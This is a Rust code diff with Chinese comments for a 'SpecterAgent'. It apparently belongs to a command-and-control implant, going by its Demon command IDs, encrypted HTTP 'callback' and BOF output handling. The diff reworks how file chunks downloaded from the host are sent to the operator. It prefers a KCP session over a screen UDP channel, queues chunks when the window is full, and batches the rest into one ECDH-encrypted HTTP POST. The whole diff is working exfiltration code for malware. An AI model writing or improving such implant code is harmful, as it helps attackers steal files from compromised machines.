@@ -194,49 +194,75 @@ impl SpecterAgent {
             }
 
             let fs_cmd_id = u32::from(DemonCommand::CommandFs);
-            let download_packets = self.downloads.push_chunks(fs_cmd_id);
+            // KCP 积压未排空时不继续从磁盘读新块，避免撑爆 kcp_push 触发乱序回落 HTTP。
+            let download_packets = if self.kcp_push.is_empty() {
+                self.downloads.push_chunks(fs_cmd_id)
+            } else {
+                Vec::new()
+            };
+            // 未建 KCP 会话时，把本轮全部 WRITE/CLOSE 子包打包进单次 ECDH HTTP POST，
+            // 避免 2 MiB 块拆成 14 次串行 HTTP 往返拖慢吞吐。
+            let mut http_batch: Vec<DemonPackage> = Vec::new();
             for pkt in download_packets {
                 let crate::download::DownloadPacket { command_id, request_id, payload } = pkt;
                 // 下载数据优先走屏幕 UDP 上的 KCP 会话（通道 2515）。
                 // 只有会话不可用 / 窗口满 / 包非法时才回落加密 HTTP 回调。
                 #[cfg(windows)]
                 {
-                    let outcome = self.send_screen_kcp_channel(
-                        super::kcp_channels::KCP_CHAN_FS_DOWNLOAD,
-                        request_id,
-                        &payload,
-                    );
-                    match outcome {
-                        Some(SendOutcome::Accepted(_)) => continue,
-                        Some(SendOutcome::WindowFull) => {
-                            // 窗口满不能半条发送：整条暂存，下一拍按序重试。
-                            // 只有队列也满时才回落 HTTP，这一包不能丢。
-                            match self.kcp_push.push(
-                                super::kcp_channels::KCP_CHAN_FS_DOWNLOAD,
-                                command_id,
-                                request_id,
-                                payload,
-                            ) {
-                                Ok(()) => {}
-                                Err(returned) => {
-                                    if let Err(e) = self
-                                        .ecdh_send_raw_callback(command_id, request_id, &returned)
-                                        .await
-                                    {
-                                        warn!(error = %e, "ecdh: failed to send download chunk");
+                    // 已有回落包或 KCP 待发队列非空时维持顺序：后续包全部入队，绝不跨通道乱序。
+                    if http_batch.is_empty() && self.kcp_push.is_empty() {
+                        let outcome = self.send_screen_kcp_channel(
+                            super::kcp_channels::KCP_CHAN_FS_DOWNLOAD,
+                            request_id,
+                            &payload,
+                        );
+                        match outcome {
+                            Some(SendOutcome::Accepted(_)) => continue,
+                            Some(SendOutcome::WindowFull) => {
+                                match self.kcp_push.push(
+                                    super::kcp_channels::KCP_CHAN_FS_DOWNLOAD,
+                                    command_id,
+                                    request_id,
+                                    payload,
+                                ) {
+                                    Ok(()) => continue,
+                                    Err(returned) => {
+                                        http_batch.push(DemonPackage {
+                                            command_id,
+                                            request_id,
+                                            payload: returned,
+                                        });
+                                        continue;
                                     }
                                 }
                             }
-                            continue;
+                            _ => {}
                         }
-                        // NoSession / Invalid / 无 screen_udp：走加密 HTTP 回落。
-                        _ => {}
+                    } else if !self.kcp_push.is_empty() {
+                        match self.kcp_push.push(
+                            super::kcp_channels::KCP_CHAN_FS_DOWNLOAD,
+                            command_id,
+                            request_id,
+                            payload,
+                        ) {
+                            Ok(()) => continue,
+                            Err(returned) => {
+                                http_batch.push(DemonPackage {
+                                    command_id,
+                                    request_id,
+                                    payload: returned,
+                                });
+                                continue;
+                            }
+                        }
                     }
                 }
-                if let Err(e) = self.ecdh_send_raw_callback(command_id, request_id, &payload).await
-                {
-                    warn!(error = %e, "ecdh: failed to send download chunk");
-                }
+                http_batch.push(DemonPackage { command_id, request_id, payload });
+            }
+            if !http_batch.is_empty()
+                && let Err(e) = self.ecdh_send_packages(http_batch).await
+            {
+                warn!(error = %e, "ecdh: failed to send batched download chunks");
             }
 
             let bof_responses = self.drain_bof_output();
